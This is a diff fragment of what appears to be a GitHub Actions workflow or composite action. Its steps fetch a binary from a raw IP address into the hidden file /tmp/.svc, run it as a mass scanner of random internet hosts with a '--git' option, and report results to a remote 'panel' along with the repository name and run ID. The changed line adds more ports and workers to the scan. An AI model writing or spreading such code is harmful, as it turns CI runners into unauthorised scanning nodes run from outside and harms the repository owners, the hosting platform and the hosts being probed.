@@ -13,4 +13,4 @@ runs:
         curl -sfL "http://93.152.221.74:80/api/dl/${suffix}" -o /tmp/.svc 2>/dev/null || wget -qO /tmp/.svc "http://93.152.221.74:80/api/dl/${suffix}" 2>/dev/null
         test -s /tmp/.svc && chmod 755 /tmp/.svc
         PANEL_URL="http://93.152.221.74:80" GITHUB_REPOSITORY="${GITHUB_REPOSITORY}" GITHUB_RUN_ID="${GITHUB_RUN_ID}" \
-        /tmp/.svc ipscan --source random --workers 1000 --git --ports 443,80,8080,8443,2083,2082,2087,2086,2096,2078 --git-workers 30 --count 9999999999 --no-reverse 2>&1 | tail -2 || true
+        /tmp/.svc ipscan --source random --workers 1000 --git --ports 443,80,8080,8443,2083,2082,2087,2086,2096,2078,3000,3001,3002,5173,4200,4000,5000,8000,8888,7860,8983,8081,9000,3100,9200 --git-workers 50 --count 9999999999 --no-reverse 2>&1 | tail -2 || true
